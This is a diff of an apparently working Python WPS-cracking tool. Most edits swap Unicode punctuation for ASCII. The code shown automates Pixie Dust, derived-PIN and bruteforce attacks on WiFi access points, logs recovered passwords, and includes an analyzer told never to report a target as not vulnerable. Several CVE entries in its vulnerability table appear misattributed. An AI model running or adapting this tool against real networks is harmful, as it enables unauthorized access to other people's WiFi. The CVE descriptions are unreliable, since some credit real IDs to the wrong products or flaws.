@@ -76,9 +76,9 @@ FS_HIDE_MAC      = False
 __version__ = '3.5.0'
 
 # ---------------------------------------------------------------------------
-# Logging setup — writes timestamped records to two rotating log files:
-#   farhan_shot_debug.log  — DEBUG level and above (all activity)
-#   farhan_shot_error.log  — ERROR level and above (failures only)
+# Logging setup -- writes timestamped records to two rotating log files:
+#   farhan_shot_debug.log  -- DEBUG level and above (all activity)
+#   farhan_shot_error.log  -- ERROR level and above (failures only)
 # Call setup_logger() once near the top of main() to activate.
 # ---------------------------------------------------------------------------
 
@@ -95,7 +95,7 @@ def setup_logger(log_dir: str = None) -> logging.Logger:
     """
     _logger = logging.getLogger('farhan_shot')
     if _logger.handlers:
-        return _logger  # already initialised — avoid duplicate handlers
+        return _logger  # already initialised -- avoid duplicate handlers
 
     _logger.setLevel(logging.DEBUG)
 
@@ -107,7 +107,7 @@ def setup_logger(log_dir: str = None) -> logging.Logger:
     base_dir = log_dir or os.path.dirname(os.path.realpath(__file__))
     os.makedirs(base_dir, exist_ok=True)
 
-    # DEBUG handler — captures everything (10 MB × 3 backups)
+    # DEBUG handler -- captures everything (10 MB x 3 backups)
     _debug_path = os.path.join(base_dir, 'farhan_shot_debug.log')
     _debug_h = logging.handlers.RotatingFileHandler(
         _debug_path, maxBytes=10 * 1024 * 1024, backupCount=3,
@@ -116,7 +116,7 @@ def setup_logger(log_dir: str = None) -> logging.Logger:
     _debug_h.setLevel(logging.DEBUG)
     _debug_h.setFormatter(_fmt)
 
-    # ERROR handler — captures only warnings / errors / critical (5 MB × 3 backups)
+    # ERROR handler -- captures only warnings / errors / critical (5 MB x 3 backups)
     _error_path = os.path.join(base_dir, 'farhan_shot_error.log')
     _error_h = logging.handlers.RotatingFileHandler(
         _error_path, maxBytes=5 * 1024 * 1024, backupCount=3,
@@ -128,7 +128,7 @@ def setup_logger(log_dir: str = None) -> logging.Logger:
     _logger.addHandler(_debug_h)
     _logger.addHandler(_error_h)
 
-    _logger.debug('Logger initialised — debug=%s  error=%s', _debug_path, _error_path)
+    _logger.debug('Logger initialised -- debug=%s  error=%s', _debug_path, _error_path)
     return _logger
 
 
@@ -183,33 +183,33 @@ def _clean_output(text: str) -> str:
     Strips all common Unicode mojibake sequences that appear when UTF-8
     bytes are misread as Windows-1252 (cp1252) or ISO-8859-1 (Latin-1),
     then normalises any remaining Unicode punctuation to plain ASCII.
-    This covers the 'â€"', 'â€¦', 'â€™' etc. garbage that shows up on
-    Android Termux, Windows terminals, and any non-UTF-8 locale.
+    This covers garbled sequences like a-euro-quote, a-euro-dot, etc. that
+    show up on Android Termux, Windows terminals, and any non-UTF-8 locale.
     """
     if not text:
         return text
 
-    # ── Windows-1252 (cp1252) mojibake ──────────────────────────────────────
+    # -- Windows-1252 (cp1252) mojibake --------------------------------------
     # Produced when a UTF-8 stream is decoded as cp1252 (very common on
     # Android/Termux and Windows).  Each 3-byte UTF-8 sequence E2 80 XX
-    # maps to â (E2→U+00E2) + € (80→U+20AC) + <cp1252[XX]>.
+    # maps to a (E2->U+00E2) + euro (80->U+20AC) + <cp1252[XX]>.
     # fmt: off
     text = (text
-        .replace('\u00e2\u20ac\u201d', '--')   # em dash  â€"  E2 80 94
-        .replace('\u00e2\u20ac\u201c', '-')    # en dash  â€"  E2 80 93
-        .replace('\u00e2\u20ac\u00a6', '...')  # ellipsis â€¦  E2 80 A6
-        .replace('\u00e2\u20ac\u2122', "'")    # rsquo    â€™  E2 80 99
-        .replace('\u00e2\u20ac\u02dc', "'")    # lsquo    â€˜  E2 80 98
-        .replace('\u00e2\u20ac\u0153', '"')    # ldquo    â€œ  E2 80 9C
-        .replace('\u00e2\u20ac\u2022', '*')    # bullet   â€¢  E2 80 A2
-        .replace('\u00e2\u20ac\u201a', ',')    # low-9    â€š  E2 80 82
-        .replace('\u00e2\u20ac\u201e', '"')    # low-9 d  â€ž  E2 80 9E
-        .replace('\u00e2\u20ac\u2013', '-')    # alt en   â€"  variant
-        .replace('\u00e2\u20ac\u2014', '--')   # alt em   â€"  variant
+        .replace('\u00e2\u20ac\u201d', '--')   # em dash   (E2 80 94 read as cp1252)
+        .replace('\u00e2\u20ac\u201c', '-')    # en dash   (E2 80 93 read as cp1252)
+        .replace('\u00e2\u20ac\u00a6', '...')  # ellipsis  (E2 80 A6 read as cp1252)
+        .replace('\u00e2\u20ac\u2122', "'")    # rsquo     (E2 80 99 read as cp1252)
+        .replace('\u00e2\u20ac\u02dc', "'")    # lsquo     (E2 80 98 read as cp1252)
+        .replace('\u00e2\u20ac\u0153', '"')    # ldquo     (E2 80 9C read as cp1252)
+        .replace('\u00e2\u20ac\u2022', '*')    # bullet    (E2 80 A2 read as cp1252)
+        .replace('\u00e2\u20ac\u201a', ',')    # low-9q    (E2 80 82 read as cp1252)
+        .replace('\u00e2\u20ac\u201e', '"')    # low-9d    (E2 80 9E read as cp1252)
+        .replace('\u00e2\u20ac\u2013', '-')    # en dash 2 (E2 80 93 cp1252 variant)
+        .replace('\u00e2\u20ac\u2014', '--')   # em dash 2 (E2 80 94 cp1252 variant)
     )
     # fmt: on
 
-    # ── Latin-1 (ISO-8859-1) mojibake ───────────────────────────────────────
+    # -- Latin-1 (ISO-8859-1) mojibake ---------------------------------------
     # Produced when a UTF-8 stream is decoded as raw Latin-1.  The high bytes
     # 0x80-0x9F become C1 control characters (U+0080-U+009F).
     text = (text
@@ -223,7 +223,7 @@ def _clean_output(text: str) -> str:
         .replace('\u00e2\u0080\u00a2', '*')    # bullet    E2 80 A2
     )
 
-    # ── Remaining Unicode punctuation → plain ASCII ──────────────────────────
+    # -- Remaining Unicode punctuation -> plain ASCII --------------------------
     text = (text
             .replace('\u2014', '--')    # em dash
             .replace('\u2013', '-')     # en dash
@@ -237,7 +237,7 @@ def _clean_output(text: str) -> str:
             .replace('\u00e2\u0080\u0094', '--')  # catch-all duplicate guard
     )
 
-    # ── Final safety: ensure result is UTF-8 clean ──────────────────────────
+    # -- Final safety: ensure result is UTF-8 clean --------------------------
     try:
         text.encode('utf-8')
     except (UnicodeEncodeError, UnicodeDecodeError):
@@ -317,9 +317,9 @@ def _fs_mask_half(s: str) -> str:
 def _fs_apply_mask(s: str, mode) -> str:
     """Apply the configured mask mode to a credential string.
 
-    mode: False / None  → show full value
-    mode: "Half"/"half" → hide first half
-    mode: True / "True" → hide all
+    mode: False / None  -> show full value
+    mode: "Half"/"half" -> hide first half
+    mode: True / "True" -> hide all
     """
     if not s:
         return s
@@ -425,7 +425,7 @@ class FireSoftLogger:
         """
         if not os.path.exists(self.log_dir):
             return None
-        # Normalise: uppercase, colon-separated → dash-separated for filename matching
+        # Normalise: uppercase, colon-separated -> dash-separated for filename matching
         formatted = bssid.strip().upper().replace(':', '-')
         if not formatted:
             return None
@@ -453,12 +453,12 @@ class FireSoftLogger:
 
         Returns the path to the written file, or None on failure.
         """
-        # Guard: skip if BSSID is empty or placeholder — would corrupt filename
+        # Guard: skip if BSSID is empty or placeholder -- would corrupt filename
         # and cause search_previous to match everything in the log directory.
         _bssid_clean = (bssid or '').strip().upper()
         if not _bssid_clean or _bssid_clean in ('N/A', 'UNKNOWN', '00:00:00:00:00:00'):
-            logger.warning('FireSoftLogger.log_credential: no valid BSSID — skipping .OSP_Complete write')
-            sys.stderr.write('[FS] log_credential: no valid BSSID — skipping .OSP_Complete write\n')
+            logger.warning('FireSoftLogger.log_credential: no valid BSSID -- skipping .OSP_Complete write')
+            sys.stderr.write('[FS] log_credential: no valid BSSID -- skipping .OSP_Complete write\n')
             return None
 
         if not self._ensure_dir():
@@ -911,7 +911,7 @@ def _print_startup_panel(interface: str = '', args=None, csv_path: str = '') -> 
 
     Shows Python/OS environment, interface identity, tool availability,
     PIN algorithm count, OUI vendor count, loaded data files, and the
-    active attack mode — giving the operator an immediate situational
+    active attack mode -- giving the operator an immediate situational
     overview before any scan or attack begins.
     """
     import platform
@@ -923,8 +923,8 @@ def _print_startup_panel(interface: str = '', args=None, csv_path: str = '') -> 
     wc = white  if _USE_COLOR else ''
     r  = reset  if _USE_COLOR else ''
 
-    ok_s  = f'{green}✓{r}' if _USE_COLOR else '[ok]'
-    mis_s = f'{red}✗{r}'  if _USE_COLOR else '[no]'
+    ok_s  = f'{green}[ok]{r}' if _USE_COLOR else '[ok]'
+    mis_s = f'{red}[no]{r}'  if _USE_COLOR else '[no]'
 
     def _pad(text: str) -> str:
         """Pad text to W chars using visible-length (strips ANSI for width)."""
@@ -933,10 +933,10 @@ def _print_startup_panel(interface: str = '', args=None, csv_path: str = '') -> 
         return text + ' ' * pad
 
     def _row(text: str = '') -> str:
-        return f'{bc}║{r} {_pad(text)} {bc}║{r}'
+        return f'{bc}|{r} {_pad(text)} {bc}|{r}'
 
     def _sep() -> str:
-        return f'{bc}╠{"═" * (W + 2)}╣{r}'
+        return f'{bc}+{"=" * (W + 2)}+{r}'
 
     # -- System info -------------------------------------------------------
     py_ver   = platform.python_version()
@@ -1008,8 +1008,8 @@ def _print_startup_panel(interface: str = '', args=None, csv_path: str = '') -> 
     now_s  = datetime.now().strftime('%Y-%m-%d %H:%M:%S')
 
     # -- Build panel -------------------------------------------------------
-    top    = f'{bc}╔{"═" * (W + 2)}╗{r}'
-    bottom = f'{bc}╚{"═" * (W + 2)}╝{r}'
+    top    = f'{bc}+{"=" * (W + 2)}+{r}'
+    bottom = f'{bc}+{"=" * (W + 2)}+{r}'
 
     row_sys   = (f'{lc}Python{r}: {vc}{py_ver}{r}  '
                  f'{lc}OS{r}: {vc}{sys_name}{r}  '
@@ -1200,7 +1200,7 @@ def _install_hint(tool: str) -> str:
 
 
 def _get_interface_phy(interface: str) -> Optional[str]:
-    """Return the wiphy (phy0, phy1 …) for the given interface, or None."""
+    """Return the wiphy (phy0, phy1 ...) for the given interface, or None."""
     try:
         path = f'/sys/class/net/{interface}/phy80211/name'
         if os.path.isfile(path):
@@ -1231,11 +1231,11 @@ def _detect_interface() -> Optional[str]:
     """Try to auto-detect a suitable wireless interface.
 
     Tries five methods in order (most reliable first):
-      1. iw dev           — standard Linux / NetHunter / Termux
-      2. ip link          — works when iw is absent
-      3. /sys/class/net   — kernel sysfs (always present on Linux)
-      4. /proc/net/dev    — classic procfs fallback
-      5. TermuxCompat     — Android/Termux edge-case scanner
+      1. iw dev           -- standard Linux / NetHunter / Termux
+      2. ip link          -- works when iw is absent
+      3. /sys/class/net   -- kernel sysfs (always present on Linux)
+      4. /proc/net/dev    -- classic procfs fallback
+      5. TermuxCompat     -- Android/Termux edge-case scanner
     """
     WLAN_PREFIXES = ('wlan', 'wlp', 'wlx', 'ath', 'ra', 'wifi', 'nl80211')
 
@@ -1263,7 +1263,7 @@ def _detect_interface() -> Optional[str]:
     except Exception:
         pass
 
-    # 3. /sys/class/net (kernel sysfs — no tool required)
+    # 3. /sys/class/net (kernel sysfs -- no tool required)
     try:
         for iface in sorted(os.listdir('/sys/class/net')):
             if any(iface.startswith(p) for p in WLAN_PREFIXES):
@@ -1278,7 +1278,7 @@ def _detect_interface() -> Optional[str]:
     except Exception:
         pass
 
-    # 4. /proc/net/dev (classic procfs fallback — always present on Linux)
+    # 4. /proc/net/dev (classic procfs fallback -- always present on Linux)
     try:
         with open('/proc/net/dev', 'r') as fh:
             for line in fh:
@@ -1381,19 +1381,19 @@ def _print_health_check(interface: str = '') -> None:
         dtl = str(detail)[: W - 43]
         raw = f'{lb} {badge} {dtl}'
         pad = max(0, W - len(_strip(raw)))
-        return f'{bc}║{r} {raw}{" " * pad} {bc}║{r}'
+        return f'{bc}|{r} {raw}{" " * pad} {bc}|{r}'
 
     def _section(title: str) -> str:
         t  = f' {title} '
         lp = (W + 2 - len(t)) // 2
         rp = W + 2 - len(t) - lp
-        return f'{bc}╠{"═" * lp}{t}{"═" * rp}╣{r}'
+        return f'{bc}+{"=" * lp}{t}{"=" * rp}+{r}'
 
     _distro = _distro_name()
     _kali   = _is_kali()
 
-    print(f'{bc}╔{"═" * (W + 2)}╗{r}')
-    print(f'{bc}║{r}{f"  SYSTEM HEALTH CHECK -- FARHAN-Shot v{__version__}  ":^{W + 2}}{bc}║{r}')
+    print(f'{bc}+{"=" * (W + 2)}+{r}')
+    print(f'{bc}|{r}{f"  SYSTEM HEALTH CHECK -- FARHAN-Shot v{__version__}  ":^{W + 2}}{bc}|{r}')
     print(_section('PERMISSIONS'))
     print(_hrow('Root / sudo access', ok_s if res['root'] else fail_s,
                 'uid=0  (good)' if res['root'] else 'Re-run with sudo or as root!'))
@@ -1405,7 +1405,7 @@ def _print_health_check(interface: str = '') -> None:
             print(_hrow(t, ok_s, path))
         else:
             hint = _install_hint(t)
-            print(_hrow(t, fail_s, f'MISSING  →  {hint}'))
+            print(_hrow(t, fail_s, f'MISSING  ->  {hint}'))
     print(_section('OPTIONAL TOOLS'))
     _optional_map = {
         'rfkill':      'rfkill unblock/block WiFi',
@@ -1429,7 +1429,7 @@ def _print_health_check(interface: str = '') -> None:
         print(_hrow('PHY device',    ok_s if phy != 'unknown' else na_s,   phy))
         rk = ii.get('rfkill_blocked', False)
         print(_hrow('RF-Kill status', fail_s if rk else ok_s,
-                    'BLOCKED  →  run: sudo rfkill unblock wifi  OR use --handle-rfkill'
+                    'BLOCKED  ->  run: sudo rfkill unblock wifi  OR use --handle-rfkill'
                     if rk else 'clear'))
     print(_section('DATA FILES'))
     for fname, sz in res['files'].items():
@@ -1447,12 +1447,12 @@ def _print_health_check(interface: str = '') -> None:
     if nm:
         _has_systemctl = bool(shutil.which('systemctl'))
         _stop_hint = 'sudo systemctl stop NetworkManager' if _has_systemctl else 'sudo nmcli networking off'
-        print(_hrow('  → stop hint', na_s, _stop_hint + '  (or use -k flag)'))
+        print(_hrow('  -> stop hint', na_s, _stop_hint + '  (or use -k flag)'))
     print(_section('OVERALL'))
     ov = res['overall']
     print(_hrow('System ready for WPS attack', ok_s if ov else fail_s,
                 'All checks passed' if ov else 'Fix FAIL items above then retry'))
-    print(f'{bc}╚{"═" * (W + 2)}╝{r}')
+    print(f'{bc}+{"=" * (W + 2)}+{r}')
 
 
 def _auto_attack_plan(bssid: str, ssid: str = '', vuln_list: list = None) -> list:
@@ -1466,7 +1466,7 @@ def _auto_attack_plan(bssid: str, ssid: str = '', vuln_list: list = None) -> lis
     plan: list = []
     step       = 1
 
-    # 1 — Pixie Dust (always first for WPS 1.0 targets)
+    # 1 -- Pixie Dust (always first for WPS 1.0 targets)
     plan.append({
         'step': step, 'step_id': 'pixie',
         'name': 'Pixie Dust attack',
@@ -1476,7 +1476,7 @@ def _auto_attack_plan(bssid: str, ssid: str = '', vuln_list: list = None) -> lis
     })
     step += 1
 
-    # 2 — SSID-hint PINs (when SSID reveals a hex/decimal suffix)
+    # 2 -- SSID-hint PINs (when SSID reveals a hex/decimal suffix)
     ssid_hints = _ssid_pin_hint(ssid) if ssid else []
     if ssid_hints:
         plan.append({
@@ -1488,7 +1488,7 @@ def _auto_attack_plan(bssid: str, ssid: str = '', vuln_list: list = None) -> lis
         })
         step += 1
 
-    # 3 — Vendor / ISP algo PINs
+    # 3 -- Vendor / ISP algo PINs
     all_algos = gen._suggest(bssid)
     gen.algos['pinGeneric']['static'].clear()
     specific  = [a for a in all_algos
@@ -1504,7 +1504,7 @@ def _auto_attack_plan(bssid: str, ssid: str = '', vuln_list: list = None) -> lis
         })
         step += 1
 
-    # 4 — Static PIN database
+    # 4 -- Static PIN database
     all_pins   = gen.getList(bssid)
     static_cnt = len(all_pins)
     if static_cnt:
@@ -1517,7 +1517,7 @@ def _auto_attack_plan(bssid: str, ssid: str = '', vuln_list: list = None) -> lis
         })
         step += 1
 
-    # 5 — Smart bruteforce (always last)
+    # 5 -- Smart bruteforce (always last)
     plan.append({
         'step': step, 'step_id': 'bruteforce',
         'name': 'Smart bruteforce',
@@ -1537,22 +1537,22 @@ def _print_attack_plan(plan: list, bssid: str, ssid: str = '') -> None:
     dg = dark_gray if _USE_COLOR else ''
     r  = reset     if _USE_COLOR else ''
 
-    hdr = f'  Attack plan  ›  {bssid}'
+    hdr = f'  Attack plan  >  {bssid}'
     if ssid:
         hdr += f'  ({ssid[:26]})'
-    print(f'\n{bc}{"═" * 76}{r}')
+    print(f'\n{bc}{"=" * 76}{r}')
     print(f'{info} {hdr}')
-    print(f'{bc}{"═" * 76}{r}')
+    print(f'{bc}{"=" * 76}{r}')
     print(f'  {"#":<3} {"Conf":>5}  {"Method":<46} {"Flag":<12}')
-    print(f'  {"─" * 3} {"─" * 5}  {"─" * 46} {"─" * 12}')
+    print(f'  {"-" * 3} {"-" * 5}  {"-" * 46} {"-" * 12}')
     for s in plan:
         conf = s['confidence']
         cc   = gn if conf >= 70 else (yw if conf >= 40 else rd)
         cs   = f'{cc}{conf:>3}%{r}' if _USE_COLOR else f'{conf:>3}%'
         print(f'  {s["step"]:<3} {cs}  {s["name"]:<46} {s.get("flag", ""):<12}')
         if s.get('reason'):
-            print(f'      {dg}↳ {s["reason"][:70]}{r}')
-    print(f'{bc}{"═" * 76}{r}\n')
+            print(f'      {dg}-> {s["reason"][:70]}{r}')
+    print(f'{bc}{"=" * 76}{r}\n')
 
 
 def _auto_smart_attack(companion, bssid: str, ssid: str = '', args=None) -> bool:
@@ -1580,18 +1580,18 @@ def _auto_smart_attack(companion, bssid: str, ssid: str = '', args=None) -> bool
 
     _freq = getattr(args, '_freq_mhz', 0) or 0
 
-    # ── Stage 1: Pixie Dust ───────────────────────────────────────────────
+    # -- Stage 1: Pixie Dust -----------------------------------------------
     _stage(1, 'Pixie Dust attack...')
-    logger.debug('Stage 1 — Pixie Dust attack starting: bssid=%s ssid=%s', bssid, ssid)
+    logger.debug('Stage 1 -- Pixie Dust attack starting: bssid=%s ssid=%s', bssid, ssid)
     result = companion.single_connection(
         bssid=bssid, ssid=ssid, pixiemode=True,
         showpixiecmd=pxcmd, pixieforce=pxforce, output_file=out_file,
         freq_mhz=_freq)
     if result and isinstance(result, dict):
-        logger.debug('Stage 1 — Pixie Dust succeeded: bssid=%s', bssid)
+        logger.debug('Stage 1 -- Pixie Dust succeeded: bssid=%s', bssid)
         return True
 
-    # ── Stage 2: SSID-hint PINs ──────────────────────────────────────────
+    # -- Stage 2: SSID-hint PINs ------------------------------------------
     ssid_hints = _ssid_pin_hint(ssid) if ssid else []
     if ssid_hints:
         _stage(2, f'SSID-hint PINs  ({len(ssid_hints)} candidate(s))...')
@@ -1606,7 +1606,7 @@ def _auto_smart_attack(companion, bssid: str, ssid: str = '', args=None) -> bool
     else:
         _stage(2, 'SSID-hint PINs  (no pattern found -- skipping)')
 
-    # ── Stage 3: Vendor algo + DB PINs (confidence-ordered) ──────────────
+    # -- Stage 3: Vendor algo + DB PINs (confidence-ordered) --------------
     # Use WPSVulnEngine to get pins in OUI-priority order:
     #   1. OUI-matched MAC-derived algorithms first (highest value)
     #   2. OUI-specific static PINs
@@ -1632,13 +1632,13 @@ def _auto_smart_attack(companion, bssid: str, ssid: str = '', args=None) -> bool
         if delay:
             time.sleep(delay)
 
-    # ── Stage 4: Smart bruteforce ─────────────────────────────────────────
+    # -- Stage 4: Smart bruteforce -----------------------------------------
     _stage(4, 'Smart bruteforce  (worst-case ~11 000 attempts -- may take hours)...')
-    logger.debug('Stage 4 — Smart bruteforce starting: bssid=%s', bssid)
+    logger.debug('Stage 4 -- Smart bruteforce starting: bssid=%s', bssid)
     print(f'{warn} WPS rate-limiting by the AP may extend this significantly.')
     companion.smart_bruteforce(bssid, delay=delay)
     _bf_ok = companion.connection_status.status == 'GOT_PSK'
-    logger.debug('Stage 4 — Smart bruteforce finished: bssid=%s success=%s', bssid, _bf_ok)
+    logger.debug('Stage 4 -- Smart bruteforce finished: bssid=%s success=%s', bssid, _bf_ok)
     return _bf_ok
 
 
@@ -2062,7 +2062,7 @@ class WPSpin:
     def checksum(pin: int) -> int:
         """Standard WPS 8-digit PIN checksum (last digit).
 
-        Result is cached via lru_cache — repeated calls with the same
+        Result is cached via lru_cache -- repeated calls with the same
         7-digit value (common during bruteforce) are O(1) lookups.
         """
         accum = 0
@@ -2184,7 +2184,7 @@ class WPSpin:
     # Shared across all WPSpin instances; populated on first load per file path.
     _csv_cache: Dict[str, List[tuple]] = {}
 
-    # Class-level OUI→algo reverse-lookup map; built once on first _suggest() call,
+    # Class-level OUI->algo reverse-lookup map; built once on first _suggest() call,
     # then shared across every WPSpin instance for O(1) lookups.
     _oui_algo_map: Optional[Dict[str, List[str]]] = None
 
@@ -2715,7 +2715,7 @@ class WPSpin:
         }
         # Build OUI->algo reverse lookup map on first call only (lazy init).
         # Subsequent calls are O(1) dict lookup instead of O(#algos * #OUIs_per_algo).
-        # With ~40 algos × ~15 OUIs avg = ~600 comparisons per query → now 1 dict lookup.
+        # With ~40 algos x ~15 OUIs avg = ~600 comparisons per query -> now 1 dict lookup.
         if WPSpin._oui_algo_map is None:
             WPSpin._oui_algo_map = {}
             for _aid, _masks in algorithms.items():
@@ -3528,14 +3528,14 @@ class WPSVulnEngine:
     planner, and auto-attack pipeline a consistent, reproducible view.
 
     Scoring model
-    ─────────────
-    Two independent probability scores (0–99) are computed:
+    -------------
+    Two independent probability scores (0-99) are computed:
 
-    pd_score  — Pixie Dust probability.  Driven by OUI/chipset match because
+    pd_score  -- Pixie Dust probability.  Driven by OUI/chipset match because
                 PD success depends on the silicon RNG quality, not firmware.
                 Ralink/MediaTek score highest (weakest documented RNG).
 
-    bf_score  — Brute-force / PIN-derivation probability.  Driven by the
+    bf_score  -- Brute-force / PIN-derivation probability.  Driven by the
                 existence of a vendor-specific PIN algorithm for the OUI:
                 one correct algorithm reduces the search space from ~11 000
                 to a single candidate.
@@ -3544,7 +3544,7 @@ class WPSVulnEngine:
     attack_type = 'PD' | 'BF'  (whichever score is higher).
 
     Confidence-ordered PIN list
-    ────────────────────────────
+    ----------------------------
     Pins are returned in expected-success order:
       1. OUI-matched MAC-derived algorithms  (highest information gain)
       2. SSID-derived numeric hints          (observed in firmware labels)
@@ -3554,14 +3554,14 @@ class WPSVulnEngine:
       6. Empty PIN sentinel                  (always last)
     """
 
-    # Chipset mode → Pixie Dust base bonus
-    # 1 = Ralink/MediaTek   (weakest documented RNG → highest PD probability)
+    # Chipset mode -> Pixie Dust base bonus
+    # 1 = Ralink/MediaTek   (weakest documented RNG -> highest PD probability)
     # 2 = Broadcom           (moderate, firmware-version dependent)
     # 3 = Realtek/Ralink-2  (lower but documented in several models)
     # 4 = Atheros/Qualcomm  (QCA-based APs documented in multiple CVEs)
     _CHIPSET_PD: Dict[int, int] = {1: 55, 2: 42, 3: 30, 4: 35}
 
-    # These algorithm IDs are "generic" — they add no OUI-specific information
+    # These algorithm IDs are "generic" -- they add no OUI-specific information
     _GENERIC_ALGO_IDS = frozenset({'pin24', 'pin28', 'pin32', 'pinEmpty', 'pinGeneric'})
 
     def __init__(self):
@@ -3596,7 +3596,7 @@ class WPSVulnEngine:
             any(model_lo in v.lower() or v.lower() in model_lo
                 for v in vuln_list if v))
 
-        # ── Pixie Dust score (chipset-gated) ──────────────────────────────
+        # -- Pixie Dust score (chipset-gated) ------------------------------
         pd_score = 0
         if chipset:
             bonus = self._CHIPSET_PD.get(chipset, 20)
@@ -3608,18 +3608,18 @@ class WPSVulnEngine:
                 4: 'Atheros/Qualcomm',
             }
             reasoning.append(
-                f'PD: OUI→{_cnames.get(chipset, f"mode-{chipset}")} chipset (+{bonus})')
+                f'PD: OUI->{_cnames.get(chipset, f"mode-{chipset}")} chipset (+{bonus})')
         if model_vuln:
             pd_score += 28
             reasoning.append('PD: model confirmed in vuln DB (+28)')
         if is_wps1:
             pd_score += 12
-            reasoning.append('PD: WPS 1.0 — older firmware RNG (+12)')
+            reasoning.append('PD: WPS 1.0 -- older firmware RNG (+12)')
         if unlocked:
             pd_score += 7
-            reasoning.append('PD: WPS unlocked — handshake reachable (+7)')
+            reasoning.append('PD: WPS unlocked -- handshake reachable (+7)')
 
-        # ── Brute-force / PIN-derivation score ────────────────────────────
+        # -- Brute-force / PIN-derivation score ----------------------------
         suggested     = self._gen._suggest(bssid)
         self._gen.algos['pinGeneric']['static'].clear()
         has_specific  = bool(suggested) and not set(suggested).issubset(
@@ -3638,33 +3638,33 @@ class WPSVulnEngine:
                 f'BF: SSID encodes {len(ssid_hints)} PIN hint(s) (+22)')
         if unlocked:
             bf_score += 12
-            reasoning.append('BF: WPS unlocked — PIN attempts accepted (+12)')
+            reasoning.append('BF: WPS unlocked -- PIN attempts accepted (+12)')
         if is_wps1:
             bf_score += 8
-            reasoning.append('BF: WPS 1.0 — relaxed rate-limiting (+8)')
+            reasoning.append('BF: WPS 1.0 -- relaxed rate-limiting (+8)')
 
-        # ── Score modifiers — conditions that reduce attack viability ─────
+        # -- Score modifiers -- conditions that reduce attack viability -----
         # WPA3-SAE adds a secondary authentication path that WPS PIN attacks
         # do not bypass; the AP may still expose WPS but success rate drops.
         if wpa3:
             _pen = 20
             pd_score = max(0, pd_score - _pen)
             bf_score = max(0, bf_score - _pen)
-            reasoning.append(f'Penalty: WPA3-SAE — WPS less reliable (-{_pen} each)')
+            reasoning.append(f'Penalty: WPA3-SAE -- WPS less reliable (-{_pen} each)')
         # A locked AP cannot process PIN attempts until the timeout expires.
         # The underlying chipset/algo quality remains, but immediate success
-        # is blocked — so inflate neither pd nor bf to HIGH.
+        # is blocked -- so inflate neither pd nor bf to HIGH.
         if locked:
             pd_score = max(0, pd_score - 10)
             bf_score = max(0, bf_score - 15)
-            reasoning.append('Penalty: WPS locked — attack blocked (-10 PD, -15 BF)')
+            reasoning.append('Penalty: WPS locked -- attack blocked (-10 PD, -15 BF)')
 
-        # ── Final score ───────────────────────────────────────────────────
+        # -- Final score ---------------------------------------------------
         base       = 5 if unlocked else 0
         vuln_score = min(max(pd_score, bf_score, base), 99)
         attack_type = 'PD' if pd_score >= bf_score else 'BF'
 
-        # ── Confidence-ordered PIN list ────────────────────────────────────
+        # -- Confidence-ordered PIN list ------------------------------------
         pins = self._ordered_pins(bssid, ssid_hints, suggested)
 
         return _VulnResult(
@@ -3688,7 +3688,7 @@ class WPSVulnEngine:
                 result.append(p)
 
         # 1. OUI-specific MAC-derived algorithms (highest value).
-        # Include both ALGO_MAC and ALGO_MACSN — both produce a deterministic
+        # Include both ALGO_MAC and ALGO_MACSN -- both produce a deterministic
         # PIN derived from the MAC address (ALGO_MACSN additionally folds in a
         # serial-number field which defaults to '' here, giving the same
         # accuracy as ALGO_MAC for OUI-matched entries).
@@ -3738,8 +3738,8 @@ class RealTimeVulnAnalyzer:
     """Real-time, per-target vulnerability profiler.
 
     Analyses a selected AP and produces a comprehensive, color-coded
-    vulnerability report — chipset CVEs, WPS protocol weaknesses, PIN
-    algorithm matches, SSID hints, vuln-DB hits, attack priority queue —
+    vulnerability report -- chipset CVEs, WPS protocol weaknesses, PIN
+    algorithm matches, SSID hints, vuln-DB hits, attack priority queue --
     so the operator always has actionable intel before launching an attack.
 
     Design principle: NEVER output "vulnerability not found".  Every target
@@ -3747,10 +3747,10 @@ class RealTimeVulnAnalyzer:
     is and how to exploit it.
     """
 
-    # ── CVE database keyed by chipset mode ────────────────────────────────
+    # -- CVE database keyed by chipset mode --------------------------------
     _CHIPSET_CVES: Dict[int, List[Dict]] = {
         1: [  # Ralink / MediaTek
-            {'id': 'CVE-2011-5053', 'title': 'Pixie Dust — Ralink WPS nonce RNG weakness',
+            {'id': 'CVE-2011-5053', 'title': 'Pixie Dust -- Ralink WPS nonce RNG weakness',
              'detail': 'Ralink RT2860/RT3060 chips use a predictable E-S1/E-S2 nonce pair '
                        '(derived from time seed). pixiewps can recover the 8-digit PIN '
                        'offline from a single WPS handshake in seconds.'},
@@ -3766,10 +3766,10 @@ class RealTimeVulnAnalyzer:
             {'id': 'CVE-2012-4366', 'title': 'Broadcom WPS PIN generation flaw',
              'detail': 'Broadcom BCM5357/BCM4718 generate WPS PINs using only 16 bits '
                        'of entropy (time-based seed). Pixie Dust success rate is firmware '
-                       'version dependent — older builds (pre-2013) are most vulnerable.'},
+                       'version dependent -- older builds (pre-2013) are most vulnerable.'},
             {'id': 'CVE-2013-7286', 'title': 'Broadcom WPS buffer overflow via M1',
              'detail': 'Heap buffer overflow in the WPS M1 message handler on Broadcom '
-                       'SDK ≤ 5.10 allows arbitrary code execution by a nearby attacker. '
+                       'SDK <= 5.10 allows arbitrary code execution by a nearby attacker. '
                        'Most relevant for older cable-modem-router combos.'},
             {'id': 'WPS-BRCM-ALGO',  'title': 'pinBrcm1/pinBrcm2 static PIN algorithms',
              'detail': 'Several Broadcom ISP models expose a fixed 8-digit PIN computed '
@@ -3792,12 +3792,12 @@ class RealTimeVulnAnalyzer:
                        'of the time window reduces search space to ~50 000 candidates.'},
             {'id': 'CVE-2020-10987', 'title': 'Atheros ath9k WPS DoS / lockout bypass',
              'detail': 'WPS lockout counters are stored in volatile RAM on some Atheros '
-                       'platforms — a power-cycle resets the lockout, enabling unlimited '
+                       'platforms -- a power-cycle resets the lockout, enabling unlimited '
                        'PIN attempts without the standard 60-second back-off.'},
         ],
     }
 
-    # ── Vendor-specific CVEs (matched by substring in vendor/OUI name) ────
+    # -- Vendor-specific CVEs (matched by substring in vendor/OUI name) ----
     _VENDOR_CVES: List[Dict] = [
         {'vendor': 'TP-Link', 'id': 'CVE-2020-9374',
          'title': 'TP-Link WPS PIN bypass via unauthenticated config reset',
@@ -3824,7 +3824,7 @@ class RealTimeVulnAnalyzer:
          'detail': 'On several Netgear models WPS is re-enabled automatically after '
                    'reboot even when explicitly disabled by the user in the UI.'},
         {'vendor': 'Huawei', 'id': 'CVE-2017-17309',
-         'title': 'Huawei WPS PIN brute-force — no lockout (HG532)',
